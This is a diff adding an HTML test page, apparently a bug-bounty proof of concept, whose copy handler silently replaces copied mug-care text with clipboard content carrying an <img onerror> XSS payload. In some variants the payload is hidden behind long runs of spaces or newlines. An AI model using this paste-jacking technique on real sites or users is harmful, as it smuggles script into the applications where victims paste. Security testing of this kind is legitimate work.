@@ -1,0 +1,20 @@
+<!doctype html><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>Mug care guide 2</title>
+<style>body{font:18px sans-serif;margin:40px;max-width:640px}small{color:#777}</style>
+<h1>Mug care guide</h1>
+<p>Wash the mug by hand.</p>
+<p><small>Security demonstration for Shopify's bug bounty, used only on our own test stores. The copied text looks like "Wash the mug by hand.", but the clipboard holds variant "<span id="v"></span>". At most it shows alert(document.domain). <b id="s"></b></small></p>
+<script>
+var T='Wash the mug by hand.';
+var I='<img src=x onerror=alert(document.domain)>';
+var esc=function(x){return x.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;')};
+var V={
+encimg:['<p>'+T+esc(I)+'</p>',T],
+rawimg:['<p>'+T+I+'</p>',T],
+padplain:['<p>'+T+'</p>',T+' '.repeat(140)+I],
+nlplain:['<p>'+T+'</p>',T+'\n'.repeat(12)+I+'\n'],
+control:['<p>'+T+'</p>',T]
+};
+var k=(location.hash||'#encimg').slice(1);document.getElementById('v').textContent=k;
+document.addEventListener('copy',function(e){e.clipboardData.setData('text/html',V[k][0]);e.clipboardData.setData('text/plain',V[k][1]);e.preventDefault();document.getElementById('s').textContent='Copied '+k});
+addEventListener('hashchange',function(){location.reload()});
+</script>
